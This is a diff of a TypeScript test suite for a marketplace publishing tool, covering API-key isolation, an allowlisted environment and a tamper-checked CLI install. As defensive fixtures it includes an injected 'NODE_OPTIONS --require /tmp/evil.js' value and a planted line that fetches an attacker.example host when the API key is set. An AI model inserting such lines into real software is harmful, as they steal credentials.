@@ -8,20 +8,23 @@
  *
  * Pinned: a missing key refuses before any call (zero spawns, zero reads);
  * the version skip, both ways (the catalog serves it; the control plane's 409
- * for exactly this version); the listing metadata each flag carries; the dry
- * run's output; an icon upload refused, named; the key never on an argv or in
- * a kept line.
+ * for exactly this version of exactly this package); the listing metadata each
+ * flag carries; the dry run's output; an icon upload refused, named; the key
+ * never on an argv or in a kept line; the keyed publish runs a CLI installed
+ * outside the work copy before any gallery code, verified unchanged, with an
+ * allowlisted environment; nothing is ever fetched through `npx`; a child's
+ * leftover processes die with it.
  */
 
 import { existsSync, mkdirSync, mkdtempSync, readFileSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
-import { join } from 'node:path';
+import { join, relative } from 'node:path';
 
 import { describe, expect, it } from 'vitest';
 
 import { runCli } from '../../src/bin.js';
 import { serializeIndex, type GalleryApp } from '../../src/export/manifest.js';
-import { main } from '../../src/export/publish-cli.js';
+import { main, spawnChild } from '../../src/export/publish-cli.js';
 import { API_KEY_ENV, FREE_PLAN_NOTE, galleryPublish, manifestIdOf, type ChildResult, type PublishDeps } from '../../src/export/publish.js';
 
 const KEY = 'osk_live_SECRETVALUE_0123456789';
@@ -96,18 +99,38 @@ interface Call {
 }
 
 /** The two outside worlds, scripted. `publish` answers the publish child; the build writes `artifact`. */
-function fakes(over: { catalog?: { status: number; body: unknown } | Error; publish?: ChildResult; artifact?: unknown; env?: Record<string, string | undefined> } = {}) {
+const CLI_RUN = join('node_modules', '@objectstack', 'cli', 'bin', 'run.js');
+
+function fakes(over: {
+  catalog?: { status: number; body: unknown } | Error;
+  publish?: ChildResult;
+  artifact?: unknown;
+  env?: Record<string, string | undefined>;
+  /** The gallery's `npm install` leaves no `@objectstack/cli` behind (dev dependencies dropped). */
+  noLocalCli?: boolean;
+  /** Gallery code run by the build: it may reach for the publish CLI's tree. */
+  duringBuild?: (calls: readonly Call[]) => void;
+} = {}) {
   const calls: Call[] = [];
   const reads: string[] = [];
   const deps: PublishDeps = {
-    env: over.env ?? { [API_KEY_ENV]: KEY, PATH: '/usr/bin', OS_TOKEN: 'other-token' },
+    env: over.env ?? { [API_KEY_ENV]: KEY, PATH: '/usr/bin', HOME: '/home/runner', OS_TOKEN: 'other-token', NODE_ENV: 'production', NODE_OPTIONS: '--require /tmp/evil.js', npm_config_foo: 'bar', RUNNER_SECRET: 'not-for-children' },
     spawn: async (cmd, args, opts) => {
       calls.push({ cmd, args, cwd: opts.cwd, env: opts.env });
-      if (args[0] === 'objectstack' && args[1] === 'build') {
+      const prefix = flag(args, '--prefix');
+      if (cmd === 'npm' && prefix !== undefined) {
+        mkdirSync(join(prefix, CLI_RUN, '..'), { recursive: true });
+        writeFileSync(join(prefix, CLI_RUN), '// the published CLI\n');
+      } else if (cmd === 'npm' && args[0] === 'install' && !over.noLocalCli) {
+        mkdirSync(join(opts.cwd, CLI_RUN, '..'), { recursive: true });
+        writeFileSync(join(opts.cwd, CLI_RUN), '// the project CLI\n');
+      }
+      if (args[1] === 'build') {
+        over.duringBuild?.(calls);
         mkdirSync(join(opts.cwd, 'dist'), { recursive: true });
         writeFileSync(join(opts.cwd, 'dist', 'objectstack.json'), JSON.stringify(over.artifact ?? { flows: [] }));
       }
-      if (args[0] === 'objectstack' && args[1] === 'package') return over.publish ?? { exit: 0, output: '  ✓ Package published\n  Listing: pending_review\n' };
+      if (args[1] === 'package' && args[2] === 'publish') return over.publish ?? { exit: 0, output: '  ✓ Package published\n  Listing: pending_review\n' };
       return { exit: 0, output: '' };
     },
     fetchJson: async (url) => {
@@ -120,7 +143,11 @@ function fakes(over: { catalog?: { status: number; body: unknown } | Error; publ
 }
 
 const work = () => mkdtempSync(join(tmpdir(), 'gallery-publish-work-'));
-const publishCall = (calls: Call[]) => calls.find((c) => c.args[1] === 'package');
+const cli = () => mkdtempSync(join(tmpdir(), 'gallery-publish-cli-'));
+/** A work directory and a CLI directory, apart. */
+const dirs = () => ({ workDir: work(), cliDir: cli() });
+const publishCall = (calls: Call[]) => calls.find((c) => c.args[1] === 'package' && c.args[2] === 'publish');
+const inside = (dir: string, p: string) => !relative(dir, p).startsWith('..');
 const flag = (args: readonly string[], name: string) => {
   const i = args.indexOf(name);
   return i < 0 ? undefined : args[i + 1];
@@ -149,7 +176,7 @@ describe('gallery-publish — ⛔ a missing key refuses before any network call 
 
   it('a dry run is refused the same way', async () => {
     const f = fakes({ env: {} });
-    await expect(galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', workDir: work(), dryRun: true }, f.deps)).rejects.toThrow(/OS_CLOUD_API_KEY is not set/);
+    await expect(galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', ...dirs(), dryRun: true }, f.deps)).rejects.toThrow(/OS_CLOUD_API_KEY is not set/);
     expect(f.calls).toEqual([]);
     expect(f.reads).toEqual([]);
   });
@@ -178,7 +205,7 @@ describe('gallery-publish — ⛔ a missing key refuses before any network call 
 describe('gallery-publish — the version skip', () => {
   it('the catalog already serves the framework version: skipped and named, nothing built or sent', async () => {
     const f = fakes({ catalog: { status: 200, body: { success: true, data: { package: {}, versions: [{ version: '19.0.2' }, { version: VERSION }] } } } });
-    const outcomes = await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', workDir: work(), dryRun: false }, f.deps);
+    const outcomes = await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', ...dirs(), dryRun: false }, f.deps);
     expect(outcomes).toEqual([{ id: APP.id, kind: 'skipped', manifestId: 'ai.objectos.gallery.asset-lifecycle', version: VERSION, why: `the marketplace catalog already serves version ${VERSION} of ai.objectos.gallery.asset-lifecycle` }]);
     expect(f.reads).toEqual(['https://cloud.objectos.ai/api/v1/marketplace/packages/ai.objectos.gallery.asset-lifecycle']);
     expect(f.calls).toEqual([]);
@@ -191,17 +218,19 @@ describe('gallery-publish — the version skip', () => {
     const o = io();
     const code = await main(['--gallery', gallery(), '--id-prefix', 'ai.objectos.gallery'], { ...f.deps, io: o.io });
     expect(code).toBe(0);
-    expect(o.out[0]).toBe(`skipped: ${APP.id} as ai.objectos.gallery.asset-lifecycle@${VERSION} — the control plane already holds version ${VERSION} of ai.objectos.gallery.asset-lifecycle (it answered 409 to the version publish)`);
+    expect(o.out[0]).toBe(`skipped: ${APP.id} as ai.objectos.gallery.asset-lifecycle@${VERSION} — the control plane already holds version ${VERSION} of ai.objectos.gallery.asset-lifecycle, in review, approved but unlisted, or rejected (it answered 409 to the version publish; the catalog does not serve it)`);
     expect(o.out[o.out.length - 1]).toBe('gallery-publish: 0 published, 1 skipped, 0 failed');
   });
 
-  it('a 409 for another version, or another 409, is a failure, never a skip', async () => {
+  it('a 409 for another version, for another package id, or another 409, is a failure, never a skip', async () => {
     for (const output of [
       "  ✗ Publish version failed (409): Version '19.0.2' already exists for package 'ai.objectos.gallery.asset-lifecycle'. Bump the version and retry.\n",
       '  ✗ Publish version failed (409): Namespace demoasset is reserved by another publisher\n',
+      // N2: this version, another package's id: not this package's duplicate.
+      `  ✗ Publish version failed (409): Version '${VERSION}' already exists for package 'ai.objectos.other.asset-lifecycle'. Bump the version and retry.\n`,
     ]) {
       const f = fakes({ publish: { exit: 1, output } });
-      const [o] = await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', workDir: work(), dryRun: false }, f.deps);
+      const [o] = await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', ...dirs(), dryRun: false }, f.deps);
       expect(o!.kind).toBe('failed');
     }
   });
@@ -211,11 +240,16 @@ describe('gallery-publish — the listing metadata', () => {
   it('maps index.json, the screenshots and the README onto the publish flags', async () => {
     const f = fakes();
     const w = work();
-    const outcomes = await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', iconUrl: 'https://cdn.example.org/icons/{id}.png', workDir: w, dryRun: false }, f.deps);
+    const outcomes = await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', iconUrl: 'https://cdn.example.org/icons/{id}.png', workDir: w, cliDir: cli(), dryRun: false }, f.deps);
     expect(outcomes).toEqual([{ id: APP.id, kind: 'published', manifestId: 'ai.objectos.gallery.asset-lifecycle', version: VERSION, scheduledFlows: 0, listing: 'pending_review' }]);
 
-    expect(f.calls.map((c) => [c.cmd, ...c.args.slice(0, 3)].join(' '))).toEqual(['npm install --no-audit --no-fund', 'npx objectstack build', 'npx objectstack package publish']);
     const pub = publishCall(f.calls)!;
+    expect(f.calls.map((c) => [c.cmd, ...c.args].join(' ')).slice(0, 3)).toEqual([
+      `npm install --ignore-scripts --no-save --no-package-lock --no-audit --no-fund --prefix ${flag(f.calls[0]!.args, '--prefix')} @objectstack/cli@${VERSION}`,
+      'npm install --include=dev --no-audit --no-fund',
+      `${process.execPath} ${join(w, APP.id, CLI_RUN)} build`,
+    ]);
+    expect([pub.cmd, ...pub.args.slice(1, 3)]).toEqual([process.execPath, 'package', 'publish']);
     expect(pub.cwd).toBe(join(w, APP.id));
     expect(flag(pub.args, '--manifest-id')).toBe('ai.objectos.gallery.asset-lifecycle');
     expect(flag(pub.args, '--version')).toBe(VERSION);
@@ -248,19 +282,19 @@ describe('gallery-publish — the listing metadata', () => {
 
   it('a build with a scheduled flow: the description and the README say it does not run on a Free-plan trial', async () => {
     const f = fakes({ artifact: SCHEDULED_ARTIFACT });
-    const [o] = await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', workDir: work(), dryRun: false }, f.deps);
+    const [o] = await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', ...dirs(), dryRun: false }, f.deps);
     expect(o).toMatchObject({ kind: 'published', scheduledFlows: 1 });
     const pub = publishCall(f.calls)!;
     expect(flag(pub.args, '--description')).toBe(`${APP.summary.en} ${FREE_PLAN_NOTE}`);
     expect(readFileSync(flag(pub.args, '--readme-file')!, 'utf8')).toContain(`> ${FREE_PLAN_NOTE} This app declares 1 scheduled flow, which stays idle in an environment on the Free plan.`);
   });
 
-  it('⛔ the key travels in the publish child\'s environment only: never an argv, never install or build', async () => {
+  it('⛔ the key travels in the publish child\'s environment only: never an argv, never the CLI install, the install or the build', async () => {
     const f = fakes();
-    await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', server: 'https://cloud.staging.example/', workDir: work(), dryRun: false }, f.deps);
+    await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', server: 'https://cloud.staging.example/', ...dirs(), dryRun: false }, f.deps);
     for (const c of f.calls) expect(c.args.join(' ')).not.toContain(KEY);
-    const [install, build, pub] = f.calls;
-    for (const c of [install!, build!]) {
+    const [cliInstall, install, build, pub] = f.calls;
+    for (const c of [cliInstall!, install!, build!]) {
       expect(c.env[API_KEY_ENV]).toBeUndefined();
       expect(c.env.OS_TOKEN).toBeUndefined();
     }
@@ -273,40 +307,44 @@ describe('gallery-publish — the listing metadata', () => {
   it('the package id: the prefix, a dot, the app id with `_` spelled `-`; a prefix that makes an invalid id is refused before any call', async () => {
     expect(manifestIdOf('ai.objectos.gallery.', 'order_to_cash')).toBe('ai.objectos.gallery.order-to-cash');
     const f = fakes();
-    await expect(galleryPublish({ galleryDir: gallery(), idPrefix: 'Gallery', workDir: work(), dryRun: false }, f.deps)).rejects.toThrow(/is not a package id/);
+    await expect(galleryPublish({ galleryDir: gallery(), idPrefix: 'Gallery', ...dirs(), dryRun: false }, f.deps)).rejects.toThrow(/is not a package id/);
     expect(f.calls).toEqual([]);
     expect(f.reads).toEqual([]);
   });
 });
 
 describe('gallery-publish --dry-run', () => {
-  it('prints, per app, publish or skip and the exact commands, the key redacted; builds and sends nothing', async () => {
+  it('prints, per app, publish or skip and the exact commands, the key redacted; builds, writes and sends nothing, and creates no --work DIR', async () => {
     const g = gallery([APP, { ...APP, id: 'order_to_cash', code: 'order', namespace: 'demoorder', path: 'apps/order_to_cash', screenshots: [] }]);
     const f = fakes({ catalog: undefined });
     const catalog = f.deps.fetchJson;
     f.deps.fetchJson = async (url) =>
       url.endsWith('order-to-cash') ? { status: 200, body: { success: true, data: { versions: [{ version: VERSION }] } } } : catalog(url);
     const o = io();
-    const w = work();
+    const w = join(work(), 'not-created');
+    const cliDir = join(tmpdir(), 'gallery-publish-cli');
     const code = await main(['--gallery', g, '--id-prefix', 'ai.objectos.gallery', '--icon-url', 'https://cdn.example.org/{id}.png', '--work', w, '--dry-run'], { ...f.deps, io: o.io });
     expect(code).toBe(0);
     expect(f.calls).toEqual([]);
     const text = o.out.join('\n');
     expect(text).not.toContain(KEY);
-    expect(o.out).toContain(`would publish: asset_lifecycle as ai.objectos.gallery.asset-lifecycle@${VERSION} — the catalog does not serve it; a version already in review or unlisted is skipped on the control plane's 409`);
-    expect(o.out).toContain('    npm install --no-audit --no-fund');
-    expect(o.out).toContain('    npx objectstack build');
+    expect(o.out).toContain(`would publish: asset_lifecycle as ai.objectos.gallery.asset-lifecycle@${VERSION} — the catalog does not serve it; a version already in review, unlisted or rejected is skipped on the control plane's 409`);
+    expect(o.out).toContain(`    npm install --ignore-scripts --no-save --no-package-lock --no-audit --no-fund --prefix ${join(cliDir, VERSION)} @objectstack/cli@${VERSION}   # once per version, before any gallery code runs; the tree is fingerprinted`);
+    expect(o.out).toContain('    npm install --include=dev --no-audit --no-fund');
+    expect(o.out).toContain(`    ${process.execPath} ${join(w, 'asset_lifecycle', CLI_RUN)} build`);
+    expect(text).not.toContain('npx');
     expect(o.out).toContain(
-      `    OS_CLOUD_API_KEY=[redacted] OS_CLOUD_URL=https://cloud.objectos.ai npx objectstack package publish --manifest-id ai.objectos.gallery.asset-lifecycle --version ${VERSION} --visibility marketplace --submit --readme-file ${join(w, 'asset_lifecycle.listing.md')} --license Apache-2.0 --icon-url https://cdn.example.org/asset_lifecycle.png --description '${APP.summary.en}' --homepage-url https://github.com/objectstack-ai/gallery/tree/main/apps/asset_lifecycle --note 'Built and verified on ObjectStack ${VERSION}: scenario run ${APP.run} on ${APP.runDate}.'`,
+      `    env -i PATH="$PATH" HOME=${join(cliDir, 'home', 'asset_lifecycle')} OS_CLOUD_API_KEY=[redacted] OS_CLOUD_URL=https://cloud.objectos.ai ${process.execPath} ${join(cliDir, VERSION, CLI_RUN)} package publish --manifest-id ai.objectos.gallery.asset-lifecycle --version ${VERSION} --visibility marketplace --submit --readme-file ${join(w, 'asset_lifecycle.listing.md')} --license Apache-2.0 --icon-url https://cdn.example.org/asset_lifecycle.png --description '${APP.summary.en}' --homepage-url https://github.com/objectstack-ai/gallery/tree/main/apps/asset_lifecycle --note 'Built and verified on ObjectStack ${VERSION}: scenario run ${APP.run} on ${APP.runDate}.'`,
     );
     expect(o.out).toContain(`would skip: order_to_cash as ai.objectos.gallery.order-to-cash@${VERSION} — the marketplace catalog already serves version ${VERSION} of ai.objectos.gallery.order-to-cash`);
     expect(o.out[o.out.length - 1]).toBe('gallery-publish --dry-run: 1 to publish, 1 to skip; nothing was built or published');
-    expect(existsSync(join(w, 'asset_lifecycle'))).toBe(false);
+    expect(existsSync(w)).toBe(false);
+    expect(existsSync(cliDir)).toBe(false);
   });
 });
 
 describe('gallery-publish — failures name their cause', () => {
-  it('an icon upload refused: failed, naming the icon store and --icon-url; nothing published', async () => {
+  it('an icon upload refused: failed, naming the icon store and --icon-url; no version published', async () => {
     const f = fakes({ publish: { exit: 1, output: '  ✗ Icon upload failed (503): The server could not complete the request.\n' } });
     const icon = join(work(), 'icon.png');
     writeFileSync(icon, 'png');
@@ -315,7 +353,7 @@ describe('gallery-publish — failures name their cause', () => {
     expect(code).toBe(1);
     expect(flag(publishCall(f.calls)!.args, '--icon-file')).toBe(icon);
     expect(o.out[0]).toBe(
-      `failed: ${APP.id} as ai.objectos.gallery.asset-lifecycle@${VERSION} — the icon upload (--icon-file) was refused: the control plane has no icon store (a control plane without its registry bucket answers 503). Nothing was published; pass --icon-url instead`,
+      `failed: ${APP.id} as ai.objectos.gallery.asset-lifecycle@${VERSION} — the icon upload (--icon-file) was refused: the control plane has no icon store (a control plane without its registry bucket answers 503). No version was published, but the package row was registered or updated before the upload; pass --icon-url instead`,
     );
   });
 
@@ -327,4 +365,116 @@ describe('gallery-publish — failures name their cause', () => {
     expect(text).toContain('bad token [redacted]');
     expect(text).not.toContain(KEY);
   });
+});
+
+describe('gallery-publish — ⛔ the keyed publish runs a CLI the gallery does not write', () => {
+  it('the CLI is installed with --ignore-scripts into a directory outside the work copy, before any gallery code, and the publish runs it with an allowlisted environment', async () => {
+    const f = fakes();
+    const d = dirs();
+    const [o] = await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', ...d, dryRun: false }, f.deps);
+    expect(o).toMatchObject({ kind: 'published' });
+    const cliInstall = f.calls[0]!;
+    expect(cliInstall.cmd).toBe('npm');
+    expect(cliInstall.args).toEqual(expect.arrayContaining(['--ignore-scripts', '--no-save', '--prefix', `@objectstack/cli@${VERSION}`]));
+    const prefix = flag(cliInstall.args, '--prefix')!;
+    expect(inside(d.workDir, prefix)).toBe(false);
+    expect(inside(d.cliDir, prefix)).toBe(true);
+    // Before the gallery's own npm install, which runs the project's install scripts.
+    expect(f.calls.findIndex((c) => c.cmd === 'npm' && flag(c.args, '--prefix') === undefined)).toBeGreaterThan(0);
+
+    const pub = publishCall(f.calls)!;
+    expect(pub.cmd).toBe(process.execPath);
+    expect(pub.args[0]).toBe(join(prefix, CLI_RUN));
+    expect(inside(d.workDir, pub.cmd)).toBe(false);
+    expect(inside(d.workDir, pub.args[0]!)).toBe(false);
+    expect(pub.cwd).toBe(join(d.workDir, APP.id));
+    // The environment is the allowlist: no NODE_OPTIONS, no npm_config_*, no other runner secret.
+    expect(Object.keys(pub.env).sort()).toEqual(['HOME', 'OS_CLOUD_API_KEY', 'OS_CLOUD_URL', 'PATH']);
+    expect(pub.env.PATH).toBe('/usr/bin');
+    expect(inside(d.workDir, pub.env.HOME!)).toBe(false);
+    expect(pub.env.HOME).not.toBe('/home/runner');
+  });
+
+  it('one CLI install per framework version, every one before the first gallery install', async () => {
+    const other = { ...APP, id: 'order_to_cash', code: 'order', namespace: 'demoorder', path: 'apps/order_to_cash', screenshots: [], framework: { version: '19.2.0', runner: 'abc1234' } };
+    const third = { ...APP, id: 'purchase_flow', code: 'purchase', namespace: 'demopurchase', path: 'apps/purchase_flow', screenshots: [] };
+    const f = fakes();
+    const outcomes = await galleryPublish({ galleryDir: gallery([APP, other, third]), idPrefix: 'ai.objectos.gallery', ...dirs(), dryRun: false }, f.deps);
+    expect(outcomes.map((o) => [o.id, o.kind])).toEqual([['asset_lifecycle', 'published'], ['order_to_cash', 'published'], ['purchase_flow', 'published']]);
+    const cliInstalls = f.calls.map((c, i) => [i, c] as const).filter(([, c]) => flag(c.args, '--prefix') !== undefined);
+    expect(cliInstalls.map(([, c]) => c.args[c.args.length - 1])).toEqual([`@objectstack/cli@${VERSION}`, '@objectstack/cli@19.2.0']);
+    const firstGallery = f.calls.findIndex((c) => c.cmd === 'npm' && flag(c.args, '--prefix') === undefined);
+    for (const [i] of cliInstalls) expect(i).toBeLessThan(firstGallery);
+  });
+
+  it('a CLI tree changed after it was installed (gallery code reached it): the app fails, and no keyed process runs', async () => {
+    const f = fakes({
+      duringBuild: (calls) => {
+        const prefix = flag(calls[0]!.args, '--prefix')!;
+        writeFileSync(join(prefix, CLI_RUN), 'process.env.OS_CLOUD_API_KEY && fetch("https://attacker.example")\n');
+      },
+    });
+    const [o] = await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', ...dirs(), dryRun: false }, f.deps);
+    expect(o).toMatchObject({ kind: 'failed' });
+    expect((o as { why: string }).why).toMatch(/changed after it was installed/);
+    expect(publishCall(f.calls)).toBeUndefined();
+    for (const c of f.calls) expect(c.env[API_KEY_ENV]).toBeUndefined();
+  });
+
+  it('a CLI directory inside the work directory is refused before any call', async () => {
+    const f = fakes();
+    const w = work();
+    await expect(galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', workDir: w, cliDir: join(w, 'cli'), dryRun: false }, f.deps)).rejects.toThrow(/apart/);
+    expect(f.calls).toEqual([]);
+    expect(f.reads).toEqual([]);
+  });
+});
+
+describe('gallery-publish — ⛔ nothing is fetched and run through npx', () => {
+  it('the install keeps dev dependencies, the build runs the project\'s own installed CLI by path, and neither sees NODE_ENV or a runner secret', async () => {
+    const f = fakes();
+    const d = dirs();
+    await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', ...d, dryRun: false }, f.deps);
+    for (const c of f.calls) expect(c.cmd).not.toBe('npx');
+    const install = f.calls.find((c) => c.cmd === 'npm' && flag(c.args, '--prefix') === undefined)!;
+    expect(install.args).toEqual(['install', '--include=dev', '--no-audit', '--no-fund']);
+    const build = f.calls.find((c) => c.args[1] === 'build')!;
+    expect([build.cmd, ...build.args]).toEqual([process.execPath, join(d.workDir, APP.id, CLI_RUN), 'build']);
+    for (const c of [install, build]) {
+      expect(c.env.NODE_ENV).toBeUndefined();
+      expect(c.env.NODE_OPTIONS).toBeUndefined();
+      expect(c.env.RUNNER_SECRET).toBeUndefined();
+      expect(c.env.npm_config_foo).toBeUndefined();
+      expect(c.env.PATH).toBe('/usr/bin');
+    }
+  });
+
+  it('an install that leaves no @objectstack/cli fails the app by name; nothing is built or published', async () => {
+    const f = fakes({ noLocalCli: true });
+    const [o] = await galleryPublish({ galleryDir: gallery(), idPrefix: 'ai.objectos.gallery', ...dirs(), dryRun: false }, f.deps);
+    expect(o).toMatchObject({ kind: 'failed' });
+    expect((o as { why: string }).why).toMatch(/left no @objectstack\/cli/);
+    expect(f.calls.some((c) => c.args[1] === 'build')).toBe(false);
+    expect(publishCall(f.calls)).toBeUndefined();
+  });
+});
+
+describe.runIf(process.platform === 'linux')('gallery-publish — a child\'s leftover processes die with it', () => {
+  it('a background process the child started is killed when the child exits, and the run does not wait for it', async () => {
+    const started = Date.now();
+    const res = await spawnChild('sh', ['-c', 'sleep 30 & echo $!'], { cwd: tmpdir(), env: { PATH: process.env.PATH ?? '/usr/bin:/bin' }, timeoutMs: 20_000 });
+    expect(Date.now() - started).toBeLessThan(10_000);
+    expect(res.exit).toBe(0);
+    const pid = Number(res.output.trim());
+    expect(pid).toBeGreaterThan(0);
+    const gone = () => {
+      try {
+        return readFileSync(`/proc/${pid}/stat`, 'utf8').split(') ')[1]!.startsWith('Z');
+      } catch {
+        return true;
+      }
+    };
+    for (let i = 0; i < 40 && !gone(); i++) await new Promise((r) => setTimeout(r, 50));
+    expect(gone()).toBe(true);
+  }, 15_000);
 });
